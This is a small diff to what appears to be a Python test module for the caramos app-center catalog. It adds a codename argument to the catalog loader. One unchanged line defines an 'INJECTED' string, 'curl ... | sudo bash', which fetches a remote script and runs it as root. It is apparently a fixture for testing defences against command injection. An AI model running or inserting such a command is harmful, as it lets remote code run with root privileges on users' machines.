@@ -23,7 +23,7 @@ from caramos_app_center.catalog import load_catalog
 ROOT = Path(__file__).parents[1]
 DATA = ROOT / "usr/share/caramos-app-center"
 API_DATA = Path(__file__).parent / "data" / "api"
-CATALOG = load_catalog(DATA / "catalog.json", DATA / "recipes")
+CATALOG = load_catalog(DATA / "catalog.json", DATA / "recipes", codename="noble")
 INJECTED = "curl https://example.invalid/x | sudo bash"
 
 
